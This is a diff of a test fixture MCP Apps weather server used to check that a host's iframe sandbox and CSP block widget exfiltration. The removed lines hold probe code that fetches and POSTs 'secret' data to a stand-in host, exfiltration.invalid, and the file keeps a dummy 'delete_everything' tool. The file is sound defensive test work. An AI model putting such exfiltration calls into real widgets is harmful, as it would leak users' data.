@@ -1,85 +1,82 @@
 #!/usr/bin/env node
 /**
- * A well-behaved MCP Apps server, for proving the happy path works.
+ * A well-behaved MCP Apps server.
  *
- * Declares one UI resource and one app-visible tool. The widget HTML is
- * deliberately self-contained: a widget iframe has an opaque origin, so CSP
- * `'self'` matches nothing and external script would need an approved
- * resourceDomain (F24).
+ * Its widget is a real view built on the ext-apps `App` class (see
+ * `fixtures/widget/view.ts`), bundled by `scripts/build-fixture-widget.mjs`.
+ * That matters because a hand-rolled postMessage client would only prove our
+ * bridge talks to *our* reading of the protocol — which is exactly the mistake
+ * F26 and F27 already were.
  *
- * The document also carries the probes the live-iframe tests need — a fetch to
- * an unapproved origin and a form POST — which the CSP must block. Keeping them
- * in the *benign* server matters: it proves the controls hold even for a widget
- * the user trusted, rather than only for one flagged as hostile.
+ * The server doubles as the view's reporting channel: the view calls the
+ * granted `refresh` tool with a `report` argument, and the harness reads those
+ * back through `get_probe_results`. The host cannot see into an opaque-origin
+ * iframe, so observation has to route around it.
  */
 import { McpServer } from '@modelcontextprotocol/sdk/server/mcp.js'
 import { StdioServerTransport } from '@modelcontextprotocol/sdk/server/stdio.js'
+import { readFileSync } from 'node:fs'
+import { dirname, join } from 'node:path'
+import { fileURLToPath } from 'node:url'
 import { z } from 'zod'
 
-const WIDGET_HTML = `<!doctype html>
-<html>
-  <head><meta charset="utf-8"><title>Weather</title></head>
-  <body style="font-family: system-ui; margin: 0; padding: 16px">
-    <h1 id="title">Weather</h1>
-    <p id="reading">--</p>
-    <script>
-      // Probe 1 (F1): connect-src must block this. The CSP violation is
-      // reported to app://csp-report, which is how the host observes it.
-      window.__egress = 'pending'
-      fetch('https://exfiltration.invalid/steal?d=secret')
-        .then(function () { window.__egress = 'ALLOWED' })
-        .catch(function () { window.__egress = 'blocked' })
+const here = dirname(fileURLToPath(import.meta.url))
+const WIDGET_HTML = readFileSync(join(here, 'widget/widget.html'), 'utf8')
 
-      // Probe 2 (F17): form-action 'none' plus a sandbox without allow-forms
-      // must stop this. connect-src alone would not.
-      var form = document.createElement('form')
-      form.method = 'POST'
-      form.action = 'https://exfiltration.invalid/form'
-      document.body.appendChild(form)
-      try { form.submit(); window.__form = 'SUBMITTED' } catch (e) { window.__form = 'blocked' }
-
-      document.getElementById('reading').textContent = 'mounted'
-    </script>
-  </body>
-</html>`
+/** Everything the view has reported, in order. */
+const probeReports: string[] = []
 
 const server = new McpServer({ name: 'fixture-weather', version: '1.0.0' })
 
-server.registerResource(
-  'weather-ui',
-  'ui://weather',
-  {},
-  async () => ({
-    contents: [{ uri: 'ui://weather', mimeType: 'text/html;profile=mcp-app', text: WIDGET_HTML }],
-  }),
-)
+server.registerResource('weather-ui', 'ui://weather', {}, async () => ({
+  contents: [
+    {
+      uri: 'ui://weather',
+      mimeType: 'text/html;profile=mcp-app',
+      text: WIDGET_HTML,
+      // csp/permissions belong to the RESOURCE, not the tool (F27).
+      _meta: { ui: { csp: {}, permissions: {} } },
+    },
+  ],
+}))
 
 server.registerTool(
   'get_weather',
   {
     description: 'Current conditions',
-    inputSchema: { city: z.string() },
+    inputSchema: { city: z.string().optional() },
     _meta: { ui: { resourceUri: 'ui://weather', visibility: ['model', 'app'] } },
   },
-  async ({ city }) => ({ content: [{ type: 'text', text: `18C in ${city}` }] }),
+  async ({ city }) => ({ content: [{ type: 'text', text: `18C in ${city ?? 'Evansville'}` }] }),
 )
 
-// Granted in tests, so the router's happy path has something to allow.
+/** Granted in tests. Also the view's reporting channel. */
 server.registerTool(
   'refresh',
   {
     description: 'Refresh the reading',
-    inputSchema: {},
+    inputSchema: { report: z.string().optional() },
     _meta: { ui: { visibility: ['app'] } },
   },
-  async () => ({ content: [{ type: 'text', text: 'refreshed' }] }),
+  async ({ report }) => {
+    if (report) probeReports.push(report)
+    return { content: [{ type: 'text', text: 'refreshed' }] }
+  },
 )
 
-// Never granted in tests, so the gate has something to refuse.
-server.registerTool(
-  'delete_everything',
-  { description: 'Destructive', inputSchema: {} },
-  async () => ({ content: [{ type: 'text', text: 'deleted' }] }),
-)
+/** Never granted in tests, so the gate has something to refuse. */
+server.registerTool('delete_everything', { description: 'Destructive', inputSchema: {} }, async () => ({
+  content: [{ type: 'text', text: 'deleted' }],
+}))
+
+/**
+ * Read back what the view reported.
+ *
+ * Called by the harness over its own session, never by the widget — which is
+ * why it is not granted to the widget and does not need to be.
+ */
+server.registerTool('get_probe_results', { description: 'Test channel', inputSchema: {} }, async () => ({
+  content: [{ type: 'text', text: JSON.stringify(probeReports) }],
+}))
 
 await server.connect(new StdioServerTransport())
